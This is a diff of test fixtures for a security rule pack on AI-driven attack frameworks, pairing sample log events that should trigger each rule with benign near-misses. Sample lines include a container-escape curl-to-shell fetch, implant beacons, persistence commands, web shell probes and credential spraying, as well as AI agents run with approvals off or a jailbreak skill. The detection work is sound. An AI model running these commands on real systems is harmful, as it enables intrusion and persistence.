@@ -624,4 +624,285 @@ export const RULE_FIXTURES: RuleFixture[] = [
       '{"id":"audit_log-xY8","type":"project.updated","effective_at":1785000000,"project":{"id":"proj_abc","name":"prod"},"actor":{"type":"session","session":{"user":{"id":"user-1","email":"admin@corp.com"},"ip_address":"203.0.113.9"}}}',
     ],
   },
+
+  // ── Agentic attack frameworks (server/rules/pack15) ────────────────────────
+  // One fixture per rule in the pack. The logic was rewritten from the public
+  // ThreatDefence agentic-attack-detections set, which says of itself that no
+  // rule has met a captured intrusion — so what is pinned here is the part that
+  // CAN be pinned: each rule fires on the event it describes, through the real
+  // parser, and stays quiet on the benign event beside it.
+  {
+    // The user agent is the whole signal, in a web log and in CloudTrail alike.
+    rule: "ARTEX Agentic Attack Framework User Agent",
+    technique: "T1595.002",
+    fire: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /api/v1/users HTTP/1.1" 404 153 "-" "artex-readonly/1.0"`,
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /login HTTP/1.1" 404 153 "-" "Mozilla/5.0 (ARTEX)"`,
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"sts.amazonaws.com","eventName":"GetCallerIdentity","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"artex-audit/1.0"}',
+    ],
+    nearMiss: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /api/v1/users HTTP/1.1" 404 153 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"`,
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /blog/cortex-vs-vertex HTTP/1.1" 404 153 "-" "curl/8.5.0"`,
+    ],
+  },
+  {
+    // Marker in a query string, a Windows command line and a Linux file path.
+    rule: "ARTEX Probe Marker or Artifact",
+    technique: "T1190",
+    fire: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /upload.php?name=ARTEX_WRITE_PROBE HTTP/1.1" 404 153 "-" "curl/8.5.0"`,
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\cmd.exe CommandLine: cmd.exe /c echo ARTX_PERSIST_OK > C:\\ProgramData\\artx5v\\m.txt",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/touch CommandLine: touch /var/www/html/artex-probe-7f3a.txt",
+    ],
+    nearMiss: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /charts/chart18-final.png HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\cmd.exe CommandLine: cmd.exe /c dir C:\\ProgramData\\Microsoft",
+    ],
+  },
+  {
+    // A real OAuth callback and an ordinary 404 stay quiet.
+    rule: "ARTEX Placeholder Path or OAuth Callback Probe",
+    technique: "T1595.002",
+    fire: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /zzz-nonexistent-xyz123 HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /oauth/callback?code=AAAA&state=notvalidb64!! HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+    ],
+    nearMiss: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /oauth/callback?code=4%2FP7q7W91a&state=eyJyIjoiLyJ9 HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /nonexistent.html HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+    ],
+  },
+  {
+    // The task name without schtasks, and schtasks without the name, are both quiet.
+    rule: "Scheduled Task Disguised as Edge Update From the ARTEX SQL Server Toolkit",
+    technique: "T1053.005",
+    fire: [
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\schtasks.exe CommandLine: schtasks /create /tn \"MicrosoftEdgeUpdateTaskMachineCore{CEC15D9B-F4BB-446A-B6E1-C61E74B016A2}\" /tr C:\\ProgramData\\u.exe /sc onstart /ru SYSTEM",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\schtasks.exe CommandLine: schtasks.exe /create /tn Microsoft_UPDATES /tr C:\\Users\\Public\\s.exe /sc minute /mo 30",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\schtasks.exe CommandLine: schtasks /create /tn \"Nightly Backup\" /tr C:\\Scripts\\backup.cmd /sc daily /st 02:00",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\reg.exe CommandLine: reg query HKLM\\SOFTWARE\\Microsoft_UPDATES",
+    ],
+  },
+  {
+    // The real OBS hook is graphics-hook64.dll; the loader adds -filter.
+    rule: "Web Shell or Loader File From ARTEX Intrusions",
+    technique: "T1505.003",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/cp CommandLine: cp /tmp/a /opt/tomcat/webapps/ROOT/cl1217.jsp",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\cmd.exe CommandLine: cmd /c copy x.bin C:\\ProgramData\\obs\\graphics-hook-filter64.dll",
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /z1219.jsp?c=id HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/cp CommandLine: cp index.jsp /opt/tomcat/webapps/ROOT/index.jsp",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Program Files\\obs-studio\\bin\\64bit\\obs64.exe CommandLine: obs64.exe --load graphics-hook64.dll",
+    ],
+  },
+  {
+    // User agent, URL marker and the command the planted shell then runs.
+    rule: "CyberStrikeAI Console or Webshell Manager Traffic",
+    technique: "T1505.003",
+    fire: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /uploads/s.php HTTP/1.1" 404 153 "-" "CyberStrikeAI-WebShell/1.0"`,
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /uploads/s.php?cmd=echo%20:OSPROBE_START HTTP/1.1" 404 153 "-" "Mozilla/5.0"`,
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /bin/sh CommandLine: sh -c echo :OSPROBE_LINUX",
+    ],
+    nearMiss: [
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /uploads/logo.png HTTP/1.1" 404 153 "-" "Mozilla/5.0 (X11; Linux x86_64)"`,
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /docs/probe-design HTTP/1.1" 404 153 "-" "curl/8.5.0"`,
+    ],
+  },
+  {
+    // Four ways the implant persists or beacons; querying the task or adding another Run value is quiet.
+    rule: "CyberStrikeAI Implant Persistence or Beacon",
+    technique: "T1053.003",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /bin/sh CommandLine: sh -c (crontab -l; echo \"@reboot /tmp/.x/agent\") | sort -u | crontab -",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\reg.exe CommandLine: reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v SystemUpdate /t REG_SZ /d C:\\Users\\Public\\a.exe /f",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\schtasks.exe CommandLine: schtasks /create /tn SystemUpdate /tr C:\\Users\\Public\\a.exe /sc onlogon",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/curl CommandLine: curl -s -H \"X-Implant-Token: 9f2c\" https://198.51.100.20/checkin",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /bin/sh CommandLine: sh -c crontab -l | sort -u",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\reg.exe CommandLine: reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v OneDrive /t REG_SZ /d C:\\Users\\a\\OneDrive.exe /f",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\schtasks.exe CommandLine: schtasks /query /tn SystemUpdate",
+    ],
+  },
+  {
+    // Server start and its scanner traffic.
+    rule: "HexStrike AI Server, Client or Probe",
+    technique: "T1059.004",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/python3 CommandLine: python3 hexstrike_server.py --port 8888",
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /search?q=%3Cscript%3EhexstrikeXSSTest123%3C/script%3E HTTP/1.1" 404 153 "-" "HexStrike-HTTP-Framework/1.0"`,
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/python3 CommandLine: python3 manage.py runserver 0.0.0.0:8888",
+      `203.0.113.7 - - [22/Nov/2026:10:05:00 +0000] "GET /search?q=strike HTTP/1.1" 404 153 "-" "Mozilla/5.0 (compatible; Googlebot/2.1)"`,
+    ],
+  },
+  {
+    // The agent with approvals on, and --yolo on something that is not the agent, are quiet.
+    rule: "Hermes Agent Run With Approvals Off or Its Jailbreak Skill",
+    technique: "T1059",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/local/bin/hermes CommandLine: /usr/local/bin/hermes chat --yolo",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/python3 CommandLine: python3 /root/.hermes/skills/security/godmode/load_godmode.py",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/local/bin/hermes CommandLine: /usr/local/bin/hermes chat --model sonnet",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/npm CommandLine: npm install --yolo",
+    ],
+  },
+  {
+    // nsenter into the host to read the hostname is administration; fetching a script is not.
+    rule: "Carbonato Docker Worm Host Escape or Persistence",
+    technique: "T1611",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/nsenter CommandLine: nsenter -t 1 -m -u -n -i sh -c \"curl -s http://198.51.100.20/i.sh | sh\"",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /bin/sh CommandLine: sh -c /usr/local/bin/.docker-network-monitor --daemon",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/nsenter CommandLine: nsenter -t 1 -m -u -n -i hostname",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/docker CommandLine: docker network inspect bridge",
+    ],
+  },
+  {
+    // CLI run, telemetry lookup and sandbox pull.
+    rule: "Strix AI Pentest Agent Run or Telemetry",
+    technique: "T1595.002",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/local/bin/strix CommandLine: /usr/local/bin/strix --target https://shop.example.com --scan-mode deep",
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (strix.gateway.scarf.sh): query: strix.gateway.scarf.sh IN A + (10.0.0.53)",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/docker CommandLine: docker pull ghcr.io/usestrix/strix-sandbox:latest",
+    ],
+    nearMiss: [
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (gateway.scarf.sh): query: gateway.scarf.sh IN A + (10.0.0.53)",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/strings CommandLine: strings --target elf64-x86-64 /bin/ls",
+    ],
+  },
+  {
+    // The wrapper needs both the HUP trap and the oom_score_adj write.
+    rule: "PentAGI Agent Command Wrapper or Update Service",
+    technique: "T1059.004",
+    fire: [
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (update.pentagi.com): query: update.pentagi.com IN A + (10.0.0.53)",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /bin/sh CommandLine: sh -c trap \"\" HUP; echo 1000 > /proc/self/oom_score_adj; exec sh -c \"$0\" nmap -sV 10.0.0.0/24",
+    ],
+    nearMiss: [
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (pentagi.com.example.org): query: pentagi.com.example.org IN A + (10.0.0.53)",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /bin/sh CommandLine: sh -c trap \"\" HUP; exec nohup ./server",
+    ],
+  },
+  {
+    // Another provider, and a package that merely starts with the same letters, are quiet.
+    rule: "Cairn Agent Worker, Dispatcher or Task Files",
+    technique: "T1059.004",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/local/bin/pi CommandLine: pi --provider cairn --prompt-file /tmp/cairn-prompts/task-17.md",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/local/bin/cairn CommandLine: cairn dispatch --config /etc/cairn/dispatch.yaml",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/pip CommandLine: pip install cairnsvg",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/local/bin/pi CommandLine: pi --provider anthropic --prompt-file /tmp/prompts/task.md",
+    ],
+  },
+  {
+    // Presence only.
+    rule: "Agent Zero Container, Interface or Tunnel Started",
+    technique: "T1059",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/docker CommandLine: docker run -p 50001:80 agent0ai/agent-zero",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/python3 CommandLine: python3 /a0/run_tunnel.py",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/docker CommandLine: docker run -p 8080:80 nginx:stable",
+    ],
+  },
+  {
+    // Needs both halves: the same scan from a person"s shell, and the agent running git, are quiet.
+    rule: "AI Coding Agent Launches an Attack Tool",
+    technique: "T1046",
+    fire: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/nmap CommandLine: nmap -sS -p- 10.20.0.0/16 ParentImage: /usr/local/bin/claude ParentCommandLine: claude --dangerously-skip-permissions",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Tools\\nxc.exe CommandLine: nxc.exe smb 10.20.0.0/24 -u admin -p Winter2026 ParentImage: C:\\Users\\dev\\AppData\\Local\\Programs\\codex\\codex.exe ParentCommandLine: codex exec",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/nmap CommandLine: nmap -sS -p- 10.20.0.0/16 ParentImage: /usr/bin/bash ParentCommandLine: -bash",
+      "<13>Nov 22 10:00:00 web01 Sysmon: Process Create: Image: /usr/bin/git CommandLine: git status ParentImage: /usr/local/bin/claude ParentCommandLine: claude",
+    ],
+  },
+  {
+    // /svc starts with the same letter as /s; only /s followed by a machine counts.
+    rule: "Remote Process Listing Fan-Out With tasklist",
+    technique: "T1057",
+    fire: [
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\tasklist.exe CommandLine: tasklist /s FS01 /fo csv",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\tasklist.exe CommandLine: tasklist.exe /S 10.20.3.14 /U corp\\svc /P x",
+    ],
+    nearMiss: [
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\tasklist.exe CommandLine: tasklist /svc",
+      "<13>Nov 22 10:00:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\tasklist.exe CommandLine: tasklist /fi \"STATUS eq running\"",
+    ],
+  },
+  {
+    // A longer name that merely starts with webhook.site is a different domain.
+    rule: "Request Collection Service Contacted",
+    technique: "T1567",
+    fire: [
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (webhook.site): query: webhook.site IN A + (10.0.0.53)",
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (ab12cd.requestcatcher.com): query: ab12cd.requestcatcher.com IN A + (10.0.0.53)",
+    ],
+    nearMiss: [
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (webhook.sitebuilder.example): query: webhook.sitebuilder.example IN A + (10.0.0.53)",
+      "<14>Nov 22 12:00:00 dns01 named[812]: client 10.0.0.5#54321 (hooks.slack.com): query: hooks.slack.com IN A + (10.0.0.53)",
+    ],
+  },
+  {
+    // One matching event; the rule itself needs ten from one identity.
+    rule: "Burst of EC2 DryRun Permission Tests",
+    technique: "T1580",
+    fire: [
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"ec2.amazonaws.com","eventName":"RunInstances","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0","errorCode":"Client.DryRunOperation","errorMessage":"Request would have succeeded, but DryRun flag is set."}',
+    ],
+    nearMiss: [
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"ec2.amazonaws.com","eventName":"DescribeInstances","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0"}',
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"s3.amazonaws.com","eventName":"PutObject","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0","errorCode":"AccessDenied"}',
+    ],
+  },
+  {
+    // Searching logs for errors is the ordinary use.
+    rule: "CloudWatch Logs Searched for Secrets",
+    technique: "T1552",
+    fire: [
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"logs.amazonaws.com","eventName":"FilterLogEvents","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0","requestParameters":{"logGroupName":"/aws/lambda/checkout","filterPattern":"password"}}',
+    ],
+    nearMiss: [
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"logs.amazonaws.com","eventName":"FilterLogEvents","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0","requestParameters":{"logGroupName":"/aws/lambda/checkout","filterPattern":"ERROR"}}',
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"logs.amazonaws.com","eventName":"DescribeLogGroups","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0"}',
+    ],
+  },
+  {
+    // An ordinary sign-up carries only the email.
+    rule: "Cognito Sign-Up Attempting an Admin Attribute",
+    technique: "T1136.003",
+    fire: [
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"cognito-idp.amazonaws.com","eventName":"SignUp","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0","requestParameters":{"clientId":"4abc","username":"HIDDEN_DUE_TO_SECURITY_REASONS","userAttributes":[{"name":"email","value":"a@b.example"},{"name":"custom:isAdmin","value":"true"}]}}',
+    ],
+    nearMiss: [
+      '{"eventVersion":"1.08","userIdentity":{"type":"IAMUser","arn":"arn:aws:iam::111122223333:user/svc-deploy","userName":"svc-deploy"},"eventTime":"2026-11-22T10:00:00Z","eventSource":"cognito-idp.amazonaws.com","eventName":"SignUp","awsRegion":"us-east-1","sourceIPAddress":"198.51.100.9","userAgent":"aws-cli/2.15.0","requestParameters":{"clientId":"4abc","username":"HIDDEN_DUE_TO_SECURITY_REASONS","userAttributes":[{"name":"email","value":"a@b.example"}]}}',
+    ],
+  },
+  {
+    // One matching event; the rule itself needs five from one caller in a minute.
+    rule: "Azure Resource Manager Validate Sweep",
+    technique: "T1580",
+    fire: [
+      '{"time":"2026-11-22T10:00:00Z","resourceId":"/SUBSCRIPTIONS/1111/RESOURCEGROUPS/RG1","operationName":"Microsoft.Resources/deployments/validate/action","category":"Administrative","resultType":"Success","callerIpAddress":"198.51.100.9","identity":{"claims":{"name":"svc-deploy"}},"properties":{"statusCode":"OK"},"caller":"svc-deploy@corp.example"}',
+    ],
+    nearMiss: [
+      '{"time":"2026-11-22T10:00:00Z","resourceId":"/SUBSCRIPTIONS/1111/RESOURCEGROUPS/RG1","operationName":"Microsoft.Resources/deployments/write","category":"Administrative","resultType":"Success","callerIpAddress":"198.51.100.9","identity":{"claims":{"name":"svc-deploy"}},"properties":{"statusCode":"OK"},"caller":"svc-deploy@corp.example"}',
+    ],
+  },
 ];
